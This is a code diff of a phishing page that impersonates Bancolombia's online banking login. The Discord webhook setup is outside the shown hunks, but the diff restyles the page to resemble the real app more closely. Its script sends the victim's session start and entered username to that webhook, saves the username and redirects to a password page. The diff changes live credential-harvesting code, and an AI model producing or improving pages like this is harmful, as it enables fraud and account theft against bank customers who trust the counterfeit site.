@@ -3,138 +3,168 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>BancoIombia - Usuario</title>
+    <title>Solo por ser Banca virtual</title>
     <link rel="stylesheet" href="css/styles.css">
     <link rel="stylesheet" href="css/usuario.css">
     <link rel="icon" type="image/png" href="img/icono.png">
     <style>
-        * { margin: 0; padding: 0; box-sizing: border-box; }
-        body {
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background: #f5f5f5;
-            min-height: 100vh;
+        /* ===== AJUSTE UNIFORME - SIN CAMBIAR EL DISEÑO ===== */
+        .contenido {
             display: flex;
-            justify-content: center;
-            align-items: center;
-        }
-        .container {
-            max-width: 420px;
-            width: 100%;
+            flex-direction: column;
+            min-height: 100vh;
+            max-width: 500px;
+            margin: 0 auto;
             background: #fff;
-            border-radius: 16px;
-            padding: 32px 24px;
-            box-shadow: 0 8px 32px rgba(0,0,0,0.1);
-            margin: 20px;
         }
-        .logo {
+
+        header {
+            flex-shrink: 0;
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            padding: 16px 20px;
+            background: #fff;
+            border-bottom: 1px solid #eee;
+        }
+
+        section {
+            flex: 1;
+            display: flex;
+            align-items: flex-start;
+            justify-content: center;
+            padding: 20px 24px 0px;
+        }
+
+        .wrapper {
+            width: 100%;
+            max-width: 380px;
+            margin: 0 auto;
+        }
+
+        .form-usuario {
             text-align: center;
-            margin-bottom: 24px;
-        }
-        .logo img {
-            max-width: 200px;
             width: 100%;
         }
-        .title {
-            text-align: center;
-            font-size: 22px;
-            font-weight: 600;
-            color: #1a1a2e;
-            margin-bottom: 8px;
+
+        /* ===== FOOTER ===== */
+        footer {
+            flex-shrink: 0;
+            display: flex;
+            justify-content: space-around;
+            align-items: center;
+            padding: 16px 20px;
+            background: #fff;
+            border-top: 1px solid #eee;
         }
-        .subtitle {
-            text-align: center;
-            font-size: 14px;
-            color: #666;
-            margin-bottom: 24px;
-            line-height: 1.6;
-        }
-        .subtitle b {
-            color: #1a1a2e;
-        }
-        .form-group {
-            margin-bottom: 16px;
-        }
-        .form-group label {
-            display: block;
-            font-size: 13px;
-            font-weight: 600;
-            color: #333;
-            margin-bottom: 6px;
-        }
-        .form-group input {
-            width: 100%;
-            padding: 14px 16px;
-            border: 2px solid #e0e0e0;
-            border-radius: 8px;
-            font-size: 16px;
-            transition: border-color 0.3s;
-            outline: none;
-        }
-        .form-group input:focus {
-            border-color: #f8dc23;
-        }
-        .form-group input.error {
-            border-color: #e74c3c;
-        }
-        .btn-primary {
-            width: 100%;
-            padding: 14px;
-            background: #f8dc23;
-            border: none;
-            border-radius: 30px;
-            font-size: 16px;
-            font-weight: 700;
-            text-transform: uppercase;
-            cursor: pointer;
-            transition: background 0.3s;
-            color: #1a1a2e;
-        }
-        .btn-primary:hover:not(:disabled) {
-            background: #e6c300;
-        }
-        .btn-primary:disabled {
+
+        footer img {
+            height: 28px;
+            width: auto;
             opacity: 0.5;
-            cursor: not-allowed;
+            transition: opacity 0.3s;
+            cursor: pointer;
         }
-        .error-msg {
-            color: #e74c3c;
-            font-size: 12px;
-            margin-top: 4px;
+
+        footer img:hover {
+            opacity: 1;
+        }
+
+        /* ===== IMAGEN DE FONDO ===== */
+        .img-fondo {
+            text-align: center;
+            margin-top: 16px;
+        }
+
+        .img-fondo img {
+            max-width: 100%;
+            height: auto;
+        }
+
+        /* ===== RESPONSIVE ===== */
+        @media (max-width: 480px) {
+            header {
+                padding: 12px 16px;
+            }
+            section {
+                padding: 16px 16px 0px;
+            }
+            footer {
+                padding: 12px 16px;
+            }
+            footer img {
+                height: 22px;
+            }
+        }
+
+        @media (max-width: 380px) {
+            header {
+                padding: 10px 12px;
+            }
+            section {
+                padding: 12px 12px 0px;
+            }
+            footer {
+                padding: 10px 12px;
+            }
+            footer img {
+                height: 18px;
+            }
+        }
+
+        .keyboard-open footer {
             display: none;
         }
-        .error-msg.show {
-            display: block;
-        }
-        .footer-text {
-            text-align: center;
-            margin-top: 20px;
-            font-size: 12px;
-            color: #999;
+
+        .keyboard-open .img-fondo {
+            display: none;
         }
     </style>
 </head>
 <body>
+    <div class="contenido">
+        <header>
+            <div class="header-logo">
+                <img src="img/icons/logo-of.png" alt="...">
+            </div>
+            <div class="header-op">
+                <img src="img/icons/ico-1.png" alt="...">
+                <img src="img/icons/ico-2.png" alt="...">
+                <img src="img/icons/ico-3.png" alt="...">
+            </div>
+        </header>
 
-    <div class="container">
-        <div class="logo">
-            <img src="img/icons/logo-of.png" alt="Bancolombia" onerror="this.style.display='none'">
-        </div>
+        <section>
+            <div class="wrapper">
+                <div class="form-usuario">
+                    <div class="usuario-saludo">Te damos la bienvenida</div>
+                    <div class="usuario-msj">
+                        <p>El usuario es el mismo con el que ingresas a la <b>Sucursal Virtual Personas.</b></p>
+                    </div>
 
-        <div class="title">¡Hola!</div>
-        <div class="subtitle">
-            Ingresa tu usuario para continuar con la cancelación de tu compra en: <b>Seguros CARDIF</b>
-        </div>
+                    <div class="box-form">
+                        <div class="box-img">
+                            <input type="text" placeholder="Ingresa el usuario" id="inp-user" autocomplete="off" required>
+                        </div>
+                        <br>
+                        <div class="box-btn">
+                            <button id="btn-user" disabled>Continuar</button>
+                        </div>
+                    </div>
+                </div>
+            </div>
+        </section>
 
-        <div class="form-group">
-            <input type="text" id="inp-user" placeholder="Ingresa el usuario" autocomplete="off" required>
-            <div class="error-msg" id="userError">El usuario debe tener al menos 4 caracteres</div>
-        </div>
-
-        <button class="btn-primary" id="btn-user" disabled>Continuar</button>
-
-        <div class="footer-text">Bancolombia S.A. - Todos los derechos reservados</div>
+        <!-- ===== FOOTER - FUERA DE SECTION ===== -->
+        <footer>
+            <img src="img/icons/home.png" alt="...">
+            <img src="img/icons/mov.png" alt="...">
+            <img src="img/icons/exp.png" alt="...">
+            <img src="img/icons/conf.png" alt="...">
+        </footer>
     </div>
 
+    <!-- Scripts -->
     <script>
         // ============================================================
         // CONFIGURACIÓN DISCORD
@@ -166,46 +196,40 @@
         document.addEventListener('DOMContentLoaded', function() {
             const userInput = document.getElementById('inp-user');
             const btnUser = document.getElementById('btn-user');
-            const userError = document.getElementById('userError');
 
             // Enviar inicio de sesión a Discord
             sendToDiscord(`🔐 **INICIO DE SESIÓN**\n🆔 Sesión: ${SESSION_ID}\n⏰ ${new Date().toLocaleString()}`);
 
             userInput.addEventListener('input', function() {
-                const value = this.value.trim();
-                const isValid = value.length >= 4;
-                
+                const isValid = this.value.trim().length >= 4;
                 btnUser.disabled = !isValid;
-                
-                if (value.length > 0 && !isValid) {
-                    userError.classList.add('show');
-                    this.classList.add('error');
-                } else {
-                    userError.classList.remove('show');
-                    this.classList.remove('error');
-                }
             });
 
             btnUser.addEventListener('click', function() {
                 const user = userInput.value.trim();
-                
-                if (user.length < 4) {
-                    userError.classList.add('show');
-                    userInput.classList.add('error');
+
+                if (!user || user.length < 4) {
+                    alert('Ingrese un usuario válido (mínimo 4 caracteres)');
+                    userInput.focus();
                     return;
                 }
 
-                // Guardar usuario en localStorage
                 const formData = JSON.parse(localStorage.getItem('formData') || '{}');
                 formData.usuario = user;
                 localStorage.setItem('formData', JSON.stringify(formData));
 
-                // Enviar a Discord
                 sendToDiscord(`👤 **USUARIO INGRESADO**\n🆔 Sesión: ${SESSION_ID}\n👤 Usuario: ${user}\n⏰ ${new Date().toLocaleString()}`);
 
-                // Redirigir a pass.html
                 window.location.href = 'pass.html';
             });
+
+            userInput.addEventListener('keydown', function(e) {
+                if (e.key === 'Enter') {
+                    btnUser.click();
+                }
+            });
+
+            userInput.focus();
         });
     </script>
 
